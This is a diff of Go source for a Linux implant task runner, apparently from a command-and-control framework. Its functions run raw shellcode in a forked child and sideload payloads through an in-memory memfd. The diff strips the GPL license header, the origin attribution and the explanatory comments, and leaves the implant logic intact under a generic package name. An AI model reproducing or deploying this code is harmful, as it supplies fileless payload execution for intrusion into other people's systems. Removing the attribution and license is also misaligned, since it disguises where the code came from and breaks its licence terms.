@@ -1,22 +1,5 @@
 package taskrunner
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"bytes"
@@ -29,9 +12,7 @@ import (
 	"syscall"
 	"unsafe"
 
-	//{{if .Config.Debug}}
 	"log"
-	//{{end}}
 )
 
 //go:linkname localTaskBeforeFork syscall.runtime_BeforeFork
@@ -43,20 +24,16 @@ func localTaskAfterFork()
 //go:linkname localTaskAfterForkInChild syscall.runtime_AfterForkInChild
 func localTaskAfterForkInChild()
 
-// LocalTask - Run shellcode in a forked child; blocks until the child exits.
-// Forking isolates the beacon from payloads that exit/execve (issue #2237).
 func LocalTask(data []byte, rwxPages bool) error {
 	dataAddr := uintptr(unsafe.Pointer(&data[0]))
 	page := getPage(dataAddr)
 	pageAddr := uintptr(unsafe.Pointer(&page[0]))
 	pageLen := uintptr(len(page))
 	dataPtr := unsafe.Pointer(&data)
-	// funcPtr trick from hershell (https://github.com/lesnuages/hershell)
 	funcPtr := *(*func())(unsafe.Pointer(&dataPtr))
 
 	runtime.LockOSThread()
 	localTaskBeforeFork()
-	// SYS_CLONE(SIGCHLD) = fork(). linux/arm64 has no SYS_FORK.
 	pid, _, errno := syscall.RawSyscall6(syscall.SYS_CLONE, uintptr(syscall.SIGCHLD), 0, 0, 0, 0, 0)
 	if errno != 0 {
 		localTaskAfterFork()
@@ -90,12 +67,10 @@ func LocalTask(data []byte, rwxPages bool) error {
 	return nil
 }
 
-// RemoteTask -
 func RemoteTask(processID int, data []byte, rwxPages bool) error {
 	return nil
 }
 
-// Sideload - Side load a library and return its output
 func Sideload(procName string, procArgs []string, _ uint32, data []byte, args []string, kill bool) (string, error) {
 	var (
 		nrMemfdCreate int
@@ -107,9 +82,7 @@ func Sideload(procName string, procArgs []string, _ uint32, data []byte, args []
 	memfdName := RandomString(8)
 	memfd, err := syscall.BytePtrFromString(memfdName)
 	if err != nil {
-		//{{if .Config.Debug}}
 		log.Printf("Error during conversion: %s\n", err)
-		//{{end}}
 		return "", err
 	}
 	if runtime.GOARCH == "386" {
@@ -122,14 +95,10 @@ func Sideload(procName string, procArgs []string, _ uint32, data []byte, args []
 	fdPath := fmt.Sprintf("/proc/%d/fd/%d", pid, fd)
 	err = os.WriteFile(fdPath, data, 0755)
 	if err != nil {
-		//{{if .Config.Debug}}
 		log.Printf("Error writing file to memfd: %s\n", err)
-		//{{end}}
 		return "", err
 	}
-	//{{if .Config.Debug}}
 	log.Printf("Data written in %s\n", fdPath)
-	//{{end}}
 	env := os.Environ()
 	newEnv := []string{
 		fmt.Sprintf("LD_PARAMS=%s", strings.Join(args, " ")),
@@ -144,19 +113,14 @@ func Sideload(procName string, procArgs []string, _ uint32, data []byte, args []
 	cmd.Env = env
 	cmd.Stdout = &stdOut
 	cmd.Stderr = &stdErr
-	//{{if .Config.Debug}}
 	log.Printf("Starging %s\n", cmd.String())
-	//{{end}}
 	wg.Add(1)
 	go startAndWait(cmd, &wg)
-	// Wait for process to terminate
 	wg.Wait()
 	if len(stdErr.Bytes()) > 0 {
 		return "", fmt.Errorf("%s", stdErr.String())
 	}
-	//{{if .Config.Debug}}
 	log.Printf("Done, stdout: %s\n", stdOut.String())
 	log.Printf("Done, stderr: %s\n", stdErr.String())
-	//{{end}}
 	return stdOut.String(), nil
 }
